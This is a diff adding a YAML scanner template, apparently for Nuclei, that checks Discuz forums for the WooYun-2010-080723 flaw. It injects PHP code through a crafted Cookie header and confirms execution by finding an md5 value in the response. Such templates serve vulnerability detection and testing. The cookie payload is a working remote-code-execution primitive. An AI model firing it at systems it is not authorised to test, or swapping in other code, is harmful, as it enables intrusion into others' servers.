@@ -1,0 +1,22 @@
+id: discuz-wooyun-2010-080723
+info:
+    name: discuz-wooyun-2010-080723
+    author: xlens
+    severity: medium
+    reference:
+        - https://github.com/vulhub/vulhub/tree/master/discuz/wooyun-2010-080723
+    tags: xlens-seed,discuz-wooyun-2010-080723
+variables:
+    rand: '{{rand_int(200000000,210000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/viewthread.php?tid=10'
+      headers:
+        Cookie: GLOBALS%5B_DCACHE%5D%5Bsmilies%5D%5Bsearcharray%5D=/.*/eui; GLOBALS%5B_DCACHE%5D%5Bsmilies%5D%5Breplacearray%5D=print_r(md5({{rand}}));
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(md5(to_string(rand))))
